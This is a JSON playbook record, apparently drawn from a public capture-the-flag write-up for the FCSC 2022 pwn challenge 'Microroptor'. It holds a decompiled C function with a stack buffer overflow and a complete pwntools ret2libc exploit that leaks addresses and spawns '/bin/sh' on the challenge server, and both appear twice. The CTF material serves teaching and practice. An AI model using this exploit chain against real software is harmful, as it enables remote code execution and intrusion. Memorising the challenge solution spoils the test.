@@ -1,0 +1,162 @@
+{
+  "id": "apoirrier-ctfs-writeups-microroptor-70cf612",
+  "technique_id": "TECH-A87DA8C8557C3FE7",
+  "name": "Microroptor",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "FCSC 2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Let's first reverse the code with Ghidra. By going into the entry function, we can see the first argument of the libc_start_main: this is our main function. The main function is quite small: There is a leaked address (which will help us overcome PIE), then read reads 0x200 characters from the user but place it only in a 32 bytes buffer, so we have a buffer overflow. This is a textbook ret2libc with PIE.",
+  "concept": "Reproduce the documented solution for Microroptor and recover the flag.",
+  "objective": "Reproduce the documented solution for Microroptor and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Analysis",
+    "Final exploit"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "FCSC{...}"
+  },
+  "lessons_learned": [],
+  "source": {
+    "repository": "apoirrier/CTFs-writeups",
+    "url": "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/FCSC2022/PWN/microroptor.md",
+    "author": "apoirrier",
+    "license": "not stated",
+    "path": "FCSC2022/PWN/microroptor.md",
+    "commit": "ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc",
+    "retrieved_at": "2026-11-23T21:43:56.900685+00:00",
+    "content_sha256": "1717f1080d1ed605cd3b60ad89401c27aca2daea3d16f2160cd493abec3dcdfa",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "47079b0682ed8a57a6482497f54705ecab4834cffff05046e457ab3162cb265e",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/FCSC2022/PWN/microroptor.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/apoirrier/CTFs-writeups/blob/ca4b7ee66fa70e0d950b4923dc32d0c40fba4adc/FCSC2022/PWN/microroptor.md"
+  ],
+  "source_repository": "apoirrier/CTFs-writeups",
+  "author": "apoirrier",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:56.900741+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Microroptor",
+      "buffer_overflow",
+      "FCSC 2022"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "Let's first reverse the code with Ghidra. By going into the entry function, we can see the first argument of the libc_start_main: this is our main function. The main function is quite small: There is a leaked address (which will help us overcome PIE), then read reads 0x200 characters from the user but place it only in a 32 bytes buffer, so we have a buffer overflow. This is a textbook ret2libc with PIE.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "undefined8 main(void)\n{\n  int iVar1;\n  char local_28 [32];\n  \n  printf(\"%p\\n\",&PTR_s_m3t4ll1cA_00104010);\n  read(0,local_28,0x200);\n  iVar1 = strncmp(local_28,PTR_s_m3t4ll1cA_00104010,9);\n  if (iVar1 == 0) {\n    puts(\"Welcome back master (of puppets)!\");\n  }\n  else {\n    puts(\"Nope, you are no master.\");\n  }\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Final exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final exploit",
+      "action": "Once I know the addresses of a couple functions like puts and printf, I can get the library used and the offsets to system and /bin/sh using this website. This enables me to call system('/bin/sh') with the same technique as above. Flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nfrom pwn import *\n\n## Launching the program (remote, local or with GDB)\nelf = ELF(\"./microroptor\")\nrop = ROP(elf)\n\ncontext.binary = elf\naddr = \"challenges.france-cybersecurity-challenge.fr\"\nport = 2052\n\ndef conn():\n    if args.LOCAL:\n        if args.GDB:\n            r = process([\"gdb\", elf.path])\n            r.recvuntil(b\"gef\\xe2\\x9e\\xa4\")\n            r.sendline(\"b system\")\n            r.recvuntil(b\"gef\\xe2\\x9e\\xa4\")\n            r.sendline(\"r\")\n        else:\n            r = process([elf.path])\n    else:\n        r = remote(addr, port)\n\n    return r\n\n# OFFSET needed to overflow the buffer until the saved rip\nOFFSET = b\"1\"*40\n\n# address of MAIN\nMAIN = 0x1178\n\ndef get_addr(sh, pie_offset, func_name):\n    PUTS_PLT = elf.plt['puts'] + pie_offset\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0] + pie_offset\n    FUNC_GOT = elf.got[func_name] + pie_offset\n    print(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p64(POP_RDI) + p64(FUNC_GOT) + p64(PUTS_PLT) + p64(MAIN+pie_offset)\n    sh.sendline(payload)\n    sh.recvline()\n\n    recv = sh.recvline().strip()\n    leak = u64(recv.ljust(8, \"\\x00\".encode()))\n    print(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    if libc != \"\":\n        libc.address = leak - libc.symbols[func_name] #Save libc base\n        print(\"libc base @ %s\" % hex(libc.address))\n    \n    return leak\n\ndef launch_shell(sh, printf_addr, pie_offset):\n    PUTS_PLT = printf_addr + 0x1f900\n    SYSTEM = printf_addr - 0xdea0\n    BINSH = printf_addr + 0x133462\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0] + pie_offset\n    \n    payload = OFFSET + p64(POP_RDI) + p64(BINSH) + p64(SYSTEM)\n    sh.sendline(payload)\n\ndef main():\n    r = conn()\n    r.recvuntil(b\"0x\")\n    leaked_pointer = 0x4010\n    real_leaked = r.recvline().strip().decode()\n    pie_offset = int(real_leaked, 16) - leaked_pointer\n    \n    printf_addr = get_addr(r, pie_offset, \"printf\")\n    r.recvuntil(b\"0x\")\n    r.recvline()\n    launch_shell(r, printf_addr, pie_offset)\n\n    r.interactive()\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "Let's first reverse the code with Ghidra. By going into the entry function, we can see the first argument of the libc_start_main: this is our main function. The main function is quite small: There is a leaked address (which will help us overcome PIE), then read reads 0x200 characters from the user but place it only in a 32 bytes buffer, so we have a buffer overflow. This is a textbook ret2libc with PIE.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "undefined8 main(void)\n{\n  int iVar1;\n  char local_28 [32];\n  \n  printf(\"%p\\n\",&PTR_s_m3t4ll1cA_00104010);\n  read(0,local_28,0x200);\n  iVar1 = strncmp(local_28,PTR_s_m3t4ll1cA_00104010,9);\n  if (iVar1 == 0) {\n    puts(\"Welcome back master (of puppets)!\");\n  }\n  else {\n    puts(\"Nope, you are no master.\");\n  }\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Final exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-exploit",
+      "phase": "exploitation",
+      "title": "Final exploit",
+      "action": "Once I know the addresses of a couple functions like puts and printf, I can get the library used and the offsets to system and /bin/sh using this website. This enables me to call system('/bin/sh') with the same technique as above. Flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nfrom pwn import *\n\n## Launching the program (remote, local or with GDB)\nelf = ELF(\"./microroptor\")\nrop = ROP(elf)\n\ncontext.binary = elf\naddr = \"challenges.france-cybersecurity-challenge.fr\"\nport = 2052\n\ndef conn():\n    if args.LOCAL:\n        if args.GDB:\n            r = process([\"gdb\", elf.path])\n            r.recvuntil(b\"gef\\xe2\\x9e\\xa4\")\n            r.sendline(\"b system\")\n            r.recvuntil(b\"gef\\xe2\\x9e\\xa4\")\n            r.sendline(\"r\")\n        else:\n            r = process([elf.path])\n    else:\n        r = remote(addr, port)\n\n    return r\n\n# OFFSET needed to overflow the buffer until the saved rip\nOFFSET = b\"1\"*40\n\n# address of MAIN\nMAIN = 0x1178\n\ndef get_addr(sh, pie_offset, func_name):\n    PUTS_PLT = elf.plt['puts'] + pie_offset\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0] + pie_offset\n    FUNC_GOT = elf.got[func_name] + pie_offset\n    print(func_name + \" GOT @ \" + hex(FUNC_GOT))\n    \n    payload = OFFSET + p64(POP_RDI) + p64(FUNC_GOT) + p64(PUTS_PLT) + p64(MAIN+pie_offset)\n    sh.sendline(payload)\n    sh.recvline()\n\n    recv = sh.recvline().strip()\n    leak = u64(recv.ljust(8, \"\\x00\".encode()))\n    print(\"Leaked libc address,  \"+func_name+\": \"+ hex(leak))\n    if libc != \"\":\n        libc.address = leak - libc.symbols[func_name] #Save libc base\n        print(\"libc base @ %s\" % hex(libc.address))\n    \n    return leak\n\ndef launch_shell(sh, printf_addr, pie_offset):\n    PUTS_PLT = printf_addr + 0x1f900\n    SYSTEM = printf_addr - 0xdea0\n    BINSH = printf_addr + 0x133462\n    POP_RDI = (rop.find_gadget(['pop rdi', 'ret']))[0] + pie_offset\n    \n    payload = OFFSET + p64(POP_RDI) + p64(BINSH) + p64(SYSTEM)\n    sh.sendline(payload)\n\ndef main():\n    r = conn()\n    r.recvuntil(b\"0x\")\n    leaked_pointer = 0x4010\n    real_leaked = r.recvline().strip().decode()\n    pie_offset = int(real_leaked, 16) - leaked_pointer\n    \n    printf_addr = get_addr(r, pie_offset, \"printf\")\n    r.recvuntil(b\"0x\")\n    r.recvline()\n    launch_shell(r, printf_addr, pie_offset)\n\n    r.interactive()\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "gdb",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:56.918445+00:00",
+  "updated_at": "2026-11-25T16:19:41.574992+00:00"
+}
